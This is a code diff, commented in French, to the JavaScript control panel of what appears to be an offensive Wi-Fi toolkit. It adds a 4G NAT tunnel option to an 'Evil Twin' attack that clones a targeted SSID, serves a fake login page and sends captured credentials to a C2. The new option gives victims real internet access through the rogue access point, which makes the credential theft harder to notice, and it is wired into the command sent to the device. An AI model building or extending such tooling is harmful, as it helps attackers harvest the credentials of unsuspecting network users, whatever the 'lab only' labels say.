@@ -49,9 +49,12 @@ export function mount(root, ctx) {
             <option value="600" selected>10 min</option>
             <option value="1800">30 min</option>
           </select>
+          <label class="check pill" for="cm-evil-nat" title="Active le NAPT lwIP : les clients du SoftAP sortent par la 4G (lab)">
+            <input type="checkbox" id="cm-evil-nat"> Tunnel NAT 4G (lab)
+          </label>
           <button class="btn danger" id="cm-evil-run">Lancer l'Evil Twin</button>
         </div>
-        <p class="muted small">Crée un réseau ouvert au nom du SSID ciblé, sert une page de connexion factice et remonte les identifiants au C2. Usage laboratoire / matériel autorisé uniquement.</p>
+        <p class="muted small">Crée un réseau ouvert au nom du SSID ciblé, sert une page de connexion factice et remonte les identifiants au C2. Avec « Tunnel NAT 4G », le SoftAP devient une passerelle vers la 4G (NAPT lwIP, DNS amont annoncé par DHCP) et la page reste joignable sur 192.168.4.1 ; le travail ne s'arrête alors qu'à la durée demandée. Usage laboratoire / matériel autorisé uniquement.</p>
       </div>
     </div>
 
@@ -301,17 +304,24 @@ export function mount(root, ctx) {
     }
     const ssid = root.querySelector("#cm-evil").value.trim();
     const dur = Number(root.querySelector("#cm-evil-dur").value);
+    const nat = root.querySelector("#cm-evil-nat").checked;
     if (!ssid) return toast({ title: "SSID cible manquant", kind: "warn" });
-    if (!confirm(`Lancer l'Evil Twin sur « ${ssid} » ? (lab uniquement)`)) return;
-    const rid = await send("evil", { ssid, dur });
+    const what = nat ? `l'Evil Twin + tunnel NAT 4G sur « ${ssid} »` : `l'Evil Twin sur « ${ssid} »`;
+    if (!confirm(`Lancer ${what} ? (lab uniquement)`)) return;
+    const rid = await send("evil", { ssid, dur, nat });
     if (rid == null) return;
     openJobConsole({
       job: "evil",
       title: `Evil Twin — ${ssid}`,
-      subtitle: "Portail captif · usage laboratoire",
+      subtitle: nat ? "Portail captif + tunnel NAT 4G · usage laboratoire" : "Portail captif · usage laboratoire",
       device: state.deviceId,
       rid,
-      fields: [["SSID cible", ssid], ["Durée", `${dur} s`], ["Module", state.deviceId]],
+      fields: [
+        ["SSID cible", ssid],
+        ["Durée", `${dur} s`],
+        ["Tunnel NAT 4G", nat ? "actif" : "non"],
+        ["Module", state.deviceId],
+      ],
     });
     syncEvilButton();
   });
